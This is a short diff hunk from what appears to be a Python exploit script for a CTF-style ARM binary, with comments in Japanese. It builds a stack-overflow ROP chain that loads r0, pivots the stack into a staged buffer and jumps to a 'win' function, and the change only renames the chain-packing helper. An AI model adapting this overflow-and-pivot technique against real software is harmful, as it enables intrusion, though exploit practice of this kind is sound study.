@@ -42,11 +42,11 @@ def run() -> bool:
     log.info("ガジェット: " + " ".join(f"{k}={v:#x}" for k, v in sym.items()))
 
     # 2段目のチェーン: armhf_pivot が `pop {r4, r5, r6, r7, pc}` する
-    stage_chain = flat(p32(0), p32(0), p32(0), p32(0), p32(sym["win"]))
+    stage_chain = flat_arch(p32(0), p32(0), p32(0), p32(0), p32(sym["win"]))
     stage = (b"\x00" * CHAIN_OFF + stage_chain).ljust(4096, b"\x00")
 
     # 1段目: 保存 lr を「r0 に g_stage+CHAIN_OFF を入れる」→「sp を移す」
-    stack = flat(b"A" * OFF_PC,
+    stack = flat_arch(b"A" * OFF_PC,
                  p32(sym["armhf_pop_r0"]), p32(sym["g_stage"] + CHAIN_OFF),
                  p32(sym["armhf_pivot"]))
     if _ws(stack):
